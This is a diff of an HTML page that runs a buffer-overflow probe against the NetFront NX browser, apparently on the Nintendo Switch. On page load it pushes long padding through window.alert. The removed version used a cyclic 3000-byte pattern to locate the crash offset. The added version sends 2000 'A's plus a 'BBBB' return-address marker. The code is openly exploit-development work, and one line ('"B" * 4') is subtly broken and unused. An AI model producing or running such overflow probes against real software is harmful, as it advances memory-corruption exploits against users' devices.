@@ -1,28 +1,26 @@
 <!DOCTYPE html>
 <html>
-<head><title>PROBE</title></head>
 <body style="background:#000;color:#0f0;font-family:monospace;">
-    <div id="log">Initializing Smasher...</div>
+    <div id="log">Preparing Offset Hammer...</div>
     <script>
         const log = (m) => document.getElementById('log').innerHTML += `<br>> ${m}`;
         
-        async function smash() {
-            log('Generating De Bruijn sequence...');
-            // Unique pattern to identify the exact offset of the crash
-            let pattern = "Aa0Aa1Bb0Bb1Cc0Cc1Dd0Dd1Ee0Ee1Ff0Ff1Gg0Gg1Hh0Hh1Ii0Ii1Jj0Jj1Kk0Kk1Ll0Ll1Mm0Mm1Nn0Nn1Oo0Oo1Pp0Pp1Qq0Qq1Rr0Rr1Ss0Ss1Tt0Tt1Uu0Uu1Vv0Vv1Ww0Ww1Xx0Xx1Yy0Yy1Zz0Zz1";
-            while(pattern.length < 3000) { pattern += "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"; }
+        async function hammer() {
+            log('Targeting 1900-2100 byte range...');
+            // We create a "padding" of 2000 bytes, then 4 bytes of 'B's
+            // If the crash happens at 'B', we have found the Return Address.
+            let padding = "A".repeat(2000);
+            let target = "B" * 4; // This is our "marker"
+            let payload = padding + "BBBB"; 
             
-            log('Pushing 3000 bytes to boundary...');
+            log('Slamming payload into NetFront NX...');
             try {
-                // We trigger the overflow via alert to force the "Notification" leak
-                window.alert(pattern.substring(0, 3000));
+                window.alert(payload);
             } catch(e) {
-                log('Caught: ' + e.message);
+                log('Error: ' + e.message);
             }
-            log('Smashed. Check the Switch notification box NOW.');
         }
-
-        window.onload = smash;
+        window.onload = hammer;
     </script>
 </body>
 </html>
